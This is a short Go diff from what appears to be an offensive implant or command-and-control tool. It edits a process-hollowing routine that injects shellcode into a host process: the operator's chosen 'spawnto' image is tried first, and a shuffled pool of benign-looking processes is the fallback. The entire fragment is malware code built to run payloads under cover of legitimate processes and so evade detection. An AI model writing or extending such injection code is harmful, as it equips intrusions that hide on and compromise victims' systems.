@@ -49,8 +49,11 @@ func shuffledHollowHosts() []string {
 // hollowProcessRandomHost hollows the first host in a per-call random order
 // that succeeds. It returns the host image used.
 func hollowProcessRandomHost(shellcode []byte) (string, error) {
+	// The operator's spawnto wins and is tried first; if that image does not
+	// exist, the benign pool still gives the technique a chance instead of
+	// failing the whole task.
 	var firstErr error
-	for _, host := range shuffledHollowHosts() {
+	for _, host := range decaySpawnHosts(spawnTargetOrDefault(""), shuffledHollowHosts()) {
 		if err := hollowProcess(host, shellcode); err == nil {
 			lastHollowHost = host
 			return host, nil
